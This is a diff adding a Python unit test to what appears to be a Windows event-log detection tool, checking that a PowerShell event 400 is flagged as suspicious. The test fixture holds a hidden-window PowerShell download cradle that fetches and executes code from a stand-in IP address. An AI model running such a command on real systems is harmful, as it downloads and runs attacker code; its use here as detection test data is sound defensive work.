@@ -180,6 +180,20 @@ class SystemTimeEventTests(unittest.TestCase):
             rows = [row for row in collect_events([changed_by(process, sid)]) if row["artifact_type"] == "eventlog-event"]
             self.assertEqual(len(run_rows({"eventlog": rows})[0].get("eventlog.system_time_changed", [])), expected, (process, sid))
 
+class ClassicPowerShellTests(unittest.TestCase):
+    def engine_event(self, event_id: int, source: tuple[str, str], command: str) -> str:
+        context = f"\tNewEngineState=Available\r\n\tHostName=ConsoleHost\r\n\tHostApplication={command}\r\n\tEngineVersion=5.1\r\n"
+        return event_xml(event_id, 3, 0, [("", "Available"), ("", "None"), ("", context)], source=source)
+
+    def test_host_application_is_read_from_the_unnamed_values(self) -> None:
+        """MS about_Eventlogs, event 400: three Data items without a name; HostApplication is a line of the third."""
+        command = "powershell.exe -NonInteractive -w hidden -Command IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a')"
+        rows = collect_events([self.engine_event(400, ("Windows PowerShell", "PowerShell"), command)])
+        flags, _ = run_rows({"eventlog": rows})
+        self.assertEqual([flag["evidence"]["host_application"] for flag in flags["eventlog.suspicious_powershell"]], [command])
+        other = collect_events([self.engine_event(400, ("Microsoft-Windows-Kernel-PnP/Configuration", "Microsoft-Windows-Kernel-PnP"), command)])
+        self.assertNotIn("eventlog.suspicious_powershell", run_rows({"eventlog": other})[0])
+
 
 if __name__ == "__main__":
     unittest.main()
